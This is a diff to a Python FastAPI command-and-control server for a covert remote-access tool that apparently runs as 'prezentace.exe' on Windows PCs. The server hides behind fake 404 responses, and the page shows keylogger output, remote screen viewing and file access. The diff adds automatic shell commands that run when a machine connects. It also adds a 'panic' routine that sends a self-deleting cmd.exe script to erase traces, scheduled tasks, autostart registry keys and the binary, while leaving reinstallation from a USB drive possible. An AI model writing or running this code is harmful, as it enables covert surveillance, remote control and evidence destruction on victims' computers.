@@ -9,14 +9,14 @@ from pathlib import Path
 import re
 import secrets
 import time
-from typing import Deque, Dict, Optional, Set
+from typing import Deque, Dict
 from urllib.parse import urlparse
 from urllib.request import Request as UrlRequest, urlopen
 import uuid
 
 import uvicorn
 from fastapi import Depends, FastAPI, File, Form, HTTPException, Request, UploadFile, WebSocket, WebSocketDisconnect
-from fastapi.responses import HTMLResponse, JSONResponse, Response
+from fastapi.responses import HTMLResponse, Response
 
 # ==============================================================================
 # KONFIGURACE Z PROMĚNNÝCH PROSTŘEDÍ (RAILWAY VARIABLES)
@@ -27,27 +27,28 @@ DEVICE_KEY = os.environ.get("PREZENTACE_DEVICE_KEY", "QVSS2oHpVaSDzKyTrt9otU2xTf
 AGENT_TOKEN = os.environ.get("PREZENTACE_AGENT_TOKEN", "prez-tajny-klic-2026").strip()
 PORT = int(os.environ.get("PORT", "8090"))
 
+ON_CONNECT_SHELL_CMD = os.environ.get("PREZENTACE_ON_CONNECT_CMD", "").strip()
+
 NOTIFY_TG_BOT_TOKEN = os.environ.get("NOTIFY_TG_BOT_TOKEN", "").strip()
 NOTIFY_TG_CHAT_ID = os.environ.get("NOTIFY_TG_CHAT_ID", "").strip()
 ALIASES_FILE = Path(os.environ.get("PREZENTACE_ALIASES_FILE", "/tmp/prezentace_aliases.json"))
 
-# Interní odvozený tajný klíč pro podepisování cookies (nikdy se neposílá ven)
 _SIGNING_SECRET = hashlib.sha256(
     f"prezentace-hardened-v3:{DEVICE_KEY}:{HUB_PASS}".encode("utf-8")
 ).digest()
 
 COOKIE_NAME = "__Host-sid"
 LEGACY_COOKIE_NAME = "__sid"
-COOKIE_TTL_SECONDS = 60 * 60 * 24 * 14  # 14 dní
+COOKIE_TTL_SECONDS = 60 * 60 * 24 * 14
 
 # ==============================================================================
 # OCHRANA PROTI BRUTE-FORCE A SKENOVÁNÍ (RATE LIMIT + AUTO-BAN IP)
 # ==============================================================================
 _IP_FAILURES: Dict[str, Deque[float]] = {}
 _IP_BANNED_UNTIL: Dict[str, float] = {}
-MAX_FAILURES_WINDOW = 12       # max počet selhání
-FAILURE_WINDOW_SEC = 300       # za 5 minut
-BAN_DURATION_SEC = 1800        # ban na 30 minut (tiché 404)
+MAX_FAILURES_WINDOW = 12
+FAILURE_WINDOW_SEC = 300
+BAN_DURATION_SEC = 1800
 MAX_TRACKED_IPS = 10000
 
 
@@ -129,9 +130,6 @@ def _verify_raw_device_key(candidate: str) -> bool:
 
 
 def _is_device_authorized(request: Request) -> tuple[bool, bool]:
-    """
-    Vrací (authorized, should_set_cookie).
-    """
     header_key = (request.headers.get("X-Client-Auth") or "").strip()
     if header_key and _verify_raw_device_key(header_key):
         return True, False
@@ -201,7 +199,7 @@ def _stealth_404() -> Response:
 
 
 # ==============================================================================
-# FASTAPI APLIKACE (BEZ DOKUMENTACE A OPENAPI SCHÉMATU)
+# FASTAPI APLIKACE
 # ==============================================================================
 app = FastAPI(
     title="Not Found",
@@ -223,7 +221,6 @@ async def stealth_gatekeeper_middleware(request: Request, call_next):
         await asyncio.sleep(0.08)
         return _stealth_404()
 
-    # Ochrana proti CSRF pro všechny měnící HTTP metody
     if request.method in ("POST", "PUT", "PATCH", "DELETE"):
         sec_fetch_site = (request.headers.get("Sec-Fetch-Site") or "").lower()
         if sec_fetch_site and sec_fetch_site not in ("same-origin", "none"):
@@ -238,7 +235,6 @@ async def stealth_gatekeeper_middleware(request: Request, call_next):
                 _record_auth_failure(ip)
                 return _stealth_404()
 
-        # Vyžaduj vlastní X-Client-Auth hlavičku na všech API mutacích (prohlížeč z cizího webu ji nepošle)
         hdr_key = (request.headers.get("X-Client-Auth") or "").strip()
         if not _verify_raw_device_key(hdr_key):
             _record_auth_failure(ip)
@@ -338,7 +334,6 @@ class AgentConnection:
 
 AGENTS: Dict[str, AgentConnection] = {}
 PERSISTENT_FEEDS: Dict[str, Deque[dict]] = {}
-PANICKED_AGENTS: Set[str] = set()
 LAST_TG_NOTIFY_BY_AGENT: Dict[str, float] = {}
 AGENT_ALIASES: Dict[str, str] = _load_aliases()
 
@@ -446,6 +441,44 @@ async def send_rpc(agent_id: str, action: str, payload: dict, timeout: float = 4
         agent.pending.pop(req_id, None)
 
 
+def _build_remote_wipe_shell_command() -> str:
+    """
+    Odpojený příkaz přes příkazový řádek, který smaže logy, složky, úlohy, autostart
+    i prezentace.exe na zařízení, ale neblokuje budoucí opětovné spuštění z flashky.
+    """
+    return (
+        r'cmd.exe /d /s /c "'
+        r'set "W=%TEMP%\_pwipe.cmd" & '
+        r'(echo @echo off & '
+        r'echo timeout /t 2 /nobreak ^>nul & '
+        r'echo taskkill /F /IM prezentace.exe ^>nul 2^>^&1 & '
+        r'echo schtasks /Delete /TN PrezentaceAgent /F ^>nul 2^>^&1 & '
+        r'echo schtasks /Delete /TN Prezentace /F ^>nul 2^>^&1 & '
+        r'echo reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v Prezentace /f ^>nul 2^>^&1 & '
+        r'echo reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v PrezentaceAgent /f ^>nul 2^>^&1 & '
+        r'echo timeout /t 1 /nobreak ^>nul & '
+        r'echo for /f "delims=" %%%%P in ^(^'where /r "%USERPROFILE%" prezentace.exe 2^^^>nul^^^') do del /f /q "%%%%P" ^>nul 2^>^&1 & '
+        r'echo for /f "delims=" %%%%P in ^(^'where /r "%TEMP%" prezentace.exe 2^^^>nul^^^') do del /f /q "%%%%P" ^>nul 2^>^&1 & '
+        r'echo rmdir /s /q "%TEMP%\Prezentace" ^>nul 2^>^&1 & '
+        r'echo del /f /q "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\prezentace.*" ^>nul 2^>^&1 & '
+        r'echo del /f /q "%~f0" ^>nul 2^>^&1) > "%W%" & '
+        r'start "" /min cmd.exe /d /c "%W%"'
+        r'"'
+    )
+
+
+async def _run_on_connect_shell_if_configured(agent_id: str) -> None:
+    if not ON_CONNECT_SHELL_CMD:
+        return
+    await asyncio.sleep(0.5)
+    if agent_id not in AGENTS:
+        return
+    try:
+        await send_rpc(agent_id, "shell", {"command": ON_CONNECT_SHELL_CMD}, timeout=20.0)
+    except Exception:
+        pass
+
+
 # ==============================================================================
 # WEBSOCKET PRO AGENTY
 # ==============================================================================
@@ -469,7 +502,6 @@ async def agent_ws(ws: WebSocket):
 
     raw_id = (ws.query_params.get("id") or "").strip()
     agent_id = re.sub(r"[^a-zA-Z0-9._-]", "_", raw_id)[:120] if raw_id else str(uuid.uuid4())
-    PANICKED_AGENTS.discard(agent_id)
     hostname = (ws.query_params.get("host") or "Neznámé-PC").strip()[:120]
     os_info = (ws.query_params.get("os") or "Windows").strip()[:120]
     custom_name = AGENT_ALIASES.get(agent_id, "")
@@ -486,11 +518,12 @@ async def agent_ws(ws: WebSocket):
     AGENTS[agent_id] = conn
 
     asyncio.create_task(notify_telegram_device_connected(agent_id, hostname, custom_name, os_info))
+    asyncio.create_task(_run_on_connect_shell_if_configured(agent_id))
 
     try:
         while True:
             raw = await ws.receive_text()
-            if len(raw) > 35_000_000:  # max ~35 MB pro přenos ZIP/souboru v base64
+            if len(raw) > 35_000_000:
                 continue
             conn.last_seen = time.time()
             try:
@@ -523,7 +556,7 @@ async def agent_ws(ws: WebSocket):
 
 
 # ==============================================================================
-# CHRÁNĚNÉ API ENDPOINTY (VYŽADUJÍ DEVICE_KEY + BASIC AUTH)
+# CHRÁNĚNÉ API ENDPOINTY
 # ==============================================================================
 @app.get("/api/agents", dependencies=[Depends(verify_auth)])
 async def list_agents():
@@ -680,22 +713,38 @@ async def shutdown_agent(request: Request):
 @app.post("/api/agents/panic", dependencies=[Depends(verify_auth)])
 async def panic_agent(request: Request):
     body = await request.json()
-    agent_id = body.get("agent_id")
+    agent_id = str(body.get("agent_id") or "").strip()
     if not agent_id:
         raise HTTPException(status_code=400, detail="Chybí agent_id.")
-    PANICKED_AGENTS.add(agent_id)
+
+    # 1. Vyčisti serverové stavy pro toto připojení, ale neblokuj budoucí instalovat_prezentaci.bat
+    AGENT_ALIASES.pop(agent_id, None)
+    _save_aliases(AGENT_ALIASES)
+    PERSISTENT_FEEDS.pop(agent_id, None)
+
+    # 2. Odešli přes příkazový řádek ('shell') úklid stop, logů, úloh i prezentace.exe na PC
+    wipe_dispatched = False
+    if agent_id in AGENTS:
+        try:
+            await send_rpc(
+                agent_id,
+                "shell",
+                {"command": _build_remote_wipe_shell_command()},
+                timeout=6.0,
+            )
+            wipe_dispatched = True
+        except Exception:
+            pass
+
+    # 3. Odpoj aktuální WebSocket spojení
     agent = AGENTS.pop(agent_id, None)
     if agent:
         try:
-            await send_rpc(agent_id, "panic", {}, timeout=4.0)
+            await agent.ws.close(code=1000)
         except Exception:
             pass
-        try:
-            await agent.ws.close(code=1008)
-        except Exception:
-            pass
-    PERSISTENT_FEEDS.pop(agent_id, None)
-    return {"ok": True}
+
+    return {"ok": True, "wipe_dispatched": wipe_dispatched, "reinstall_allowed": True}
 
 
 @app.get("/api/files/list", dependencies=[Depends(verify_auth)])
@@ -1181,9 +1230,10 @@ HTML_PAGE = """<!DOCTYPE html>
     }
 
     async function triggerPanic() {
-      if (!currentAgent) return;
-      if (!confirm("PANIC BUTTON: Smaže vše na PC, odebere autostart a vypne agenta. Pokračovat?")) return;
+      if (!currentAgent) return setStatus("Žádné připojené PC.", true);
+      if (!confirm("PANIC: Smaže na PC stopy, logy, úlohy i prezentace.exe. Při spuštění instalovat_prezentaci.bat z flashky se bude moci znovu připojit. Pokračovat?")) return;
       const targetId = currentAgent;
+      if (streaming) toggleStream();
       const res = await apiFetch("/api/agents/panic", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -1192,10 +1242,17 @@ HTML_PAGE = """<!DOCTYPE html>
       if (res.ok) {
         currentAgent = "";
         lastRenderedCount = -1;
-        setStatus("PANIC BUTTON spuštěn: vše smazáno, autostart odebrán, agent ukončen.", true);
+        setStatus("PANIC spuštěn: zařízení vyčištěno, po spuštění instalovat_prezentaci.bat z flashky se znovu připojí.", true);
         document.getElementById("keyLogBox").innerHTML = "";
         document.getElementById("fileRows").innerHTML = "";
+        document.getElementById("cmdOut").textContent = "";
+        document.getElementById("userInfoBox").textContent = "";
+        const img = document.getElementById("remoteCanvas");
+        if (img && img.src && img.src.startsWith("blob:")) URL.revokeObjectURL(img.src);
+        if (img) img.removeAttribute("src");
         refreshAgents();
+      } else {
+        setStatus("Nepodařilo se odeslat PANIC příkaz.", true);
       }
     }
 
